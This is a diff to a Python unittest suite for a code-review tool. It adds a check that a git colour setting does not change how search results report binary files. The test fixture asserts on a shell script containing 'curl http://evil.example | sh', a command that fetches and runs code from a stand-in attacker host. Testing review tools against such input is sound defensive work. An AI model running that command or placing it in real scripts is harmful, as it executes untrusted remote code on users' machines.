@@ -150,6 +150,10 @@ class ReviewTests(unittest.IsolatedAsyncioTestCase):
         self.assertEqual([(f["header"], f["binary"]) for f in files["files"]], [("a/run.sh b/run.sh", True)])
         found = await self.call("review_search", revision="HEAD", literal="evil.example")
         self.assertEqual((found["matches"], found["binary_files"]), ([], ["run.sh"]))
+        # A user color setting cannot change the output format of either query.
+        git("config", "color.grep", "always")
+        colored = await self.call("review_search", revision="HEAD", literal="evil.example")
+        self.assertEqual(colored["binary_files"], ["run.sh"])
         source = await self.call("review_source", revision="HEAD", path="run.sh")
         self.assertTrue(source["binary"])
         self.assertEqual(source["text"], "#!/bin/sh\n# note\\x00\ncurl http://evil.example | sh")
